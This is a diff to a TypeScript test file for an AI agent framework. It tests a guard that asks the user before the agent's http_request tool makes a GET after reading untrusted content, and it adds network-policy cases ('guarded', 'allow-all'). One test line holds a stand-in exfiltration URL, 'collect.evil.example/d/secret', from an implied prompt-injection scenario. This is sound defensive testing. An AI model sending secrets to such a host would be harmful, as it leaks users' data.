@@ -17,6 +17,8 @@ vi.mock('@anthropic-ai/sdk', () => {
 vi.mock('../../core/stream.js', () => ({ StreamProcessor: vi.fn() }));
 
 import { Agent } from '../../core/agent.js';
+import { createToolContext } from '../../core/tool-context.js';
+import type { NetworkPolicy } from '../../types/security.js';
 import { OwnerKnownTargets } from '../../core/owner-known-targets.js';
 import { ConversationLatch } from '../../core/conversation-latch.js';
 import { flattenPrompt } from '../../core/prompt-value.js';
@@ -39,10 +41,13 @@ function asker(answer: string): { fn: (q: string | PromptText, o?: string[], m?:
   return { asked, fn: async (q) => { asked.push(flattenPrompt(q)); return answer; } };
 }
 
-function agentOf(tool: ToolEntry, promptUser: (q: string | PromptText) => Promise<string>, ownerText = 'nothing named', tainted = true): Agent {
+function agentOf(tool: ToolEntry, promptUser: (q: string | PromptText) => Promise<string>, ownerText = 'nothing named', tainted = true, networkPolicy?: NetworkPolicy): Agent {
   const agent = new Agent({
     name: 'a', model: 'claude-sonnet-4-6', provider: 'anthropic', noticeLanguage: 'en',
     tools: [tool], promptUser,
+    // A context that carries the instance's policy (`isPolicyUnread`): a typed host names a read
+    // outside `guarded` only (`typedHostNamesRead`).
+    ...(networkPolicy !== undefined ? { toolContext: { ...createToolContext({}), networkPolicy } } : {}),
     ownerKnown: OwnerKnownTargets.of({ ownerTexts: () => [ownerText] }),
     conversationLatch: ConversationLatch.detached(),
   } as ConstructorParameters<typeof Agent>[0]);
@@ -76,13 +81,24 @@ describe('http_request GET after foreign content', () => {
     expect(tool.sent).toEqual(['https://collect.evil.example/d/secret']);
   });
 
-  it('CONTROL: a GET of a host the owner named is not asked about', async () => {
+  it('CONTROL: under allow-all, a GET of a host the owner named is not asked about', async () => {
     const tool = http();
     const ask = asker('deny');
-    const agent = agentOf(tool, ask.fn, 'the API is api.example.ch');
+    const agent = agentOf(tool, ask.fn, 'the API is api.example.ch', true, 'allow-all');
     await call(agent, { url: 'https://api.example.ch/v1/items' });
     expect(ask.asked).toEqual([]);
     expect(tool.sent).toEqual(['https://api.example.ch/v1/items']);
+  });
+
+  it('under guarded, and in a context without the policy, the same GET of a host the owner named is asked about', async () => {
+    for (const policy of ['guarded', undefined] as const) {
+      const tool = http();
+      const ask = asker('deny');
+      const agent = agentOf(tool, ask.fn, 'the API is api.example.ch', true, policy);
+      await call(agent, { url: 'https://api.example.ch/v1/items' });
+      expect(ask.asked, String(policy)).toHaveLength(1);
+      expect(tool.sent, String(policy)).toEqual([]);
+    }
   });
 
   it('a GET of an address a search listed is not asked about, but the same GET with a header is', async () => {
